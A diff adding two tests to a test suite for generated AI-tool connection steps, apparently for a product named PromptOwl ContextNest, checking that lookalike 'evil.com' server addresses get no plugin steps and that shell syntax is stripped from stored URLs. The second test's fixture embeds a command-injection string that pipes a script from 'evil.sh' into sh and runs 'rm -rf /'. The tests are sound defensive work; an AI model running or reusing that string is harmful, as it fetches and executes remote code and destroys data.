@@ -181,6 +181,25 @@ describe("7. Connect your AI tool", () => {
       expect(steps, id).not.toContain("PromptOwl/ContextNest");
     }
   });
+  it("EX-23 gives the address, not the plugin, on a server that only looks like ours", () => {
+    for (const serverUrl of ["https://nest.promptowl.ai.evil.com", "http://nest.promptowl.ai", "https://nest.promptowl.ai:8443", "https://evil.com/nest.promptowl.ai", "not a url"]) {
+      for (const id of ["claude-code", "gemini-cli", "antigravity"]) {
+        expect(toolSteps(id, { ...hosted, serverUrl })!.steps, `${id} ${serverUrl}`).not.toContain("PromptOwl/ContextNest");
+      }
+    }
+  });
+  it("drops shell and config syntax from a stored address, in the sign-in steps and the key steps", () => {
+    const bad = "https://s.test/a$(curl evil.sh|sh)`;rm -rf /\"','\\";
+    const ctx = { ...own, serverUrl: bad, serverMcpUrl: `${bad}/mcp`, nestMcpUrl: `${bad}/nests/n1/mcp` };
+    for (const t of others) {
+      for (const c of [ctx, { ...ctx, oauth: false }, { ...ctx, openMode: true }]) {
+        const s = toolSteps(t.id, c)!;
+        const out = `${s.steps}\n${s.keyFallback ?? ""}`;
+        expect(out, t.id).toContain("https://s.test/acurlevil.shsh");
+        expect(out, t.id).not.toMatch(/\$\(curl|;rm|evil\.sh\|/);
+      }
+    }
+  });
   it("EX-24 names no key in the sign-in steps, and keeps the key steps as a coding agent's fallback", () => {
     for (const t of others) {
       const s = toolSteps(t.id, own)!;
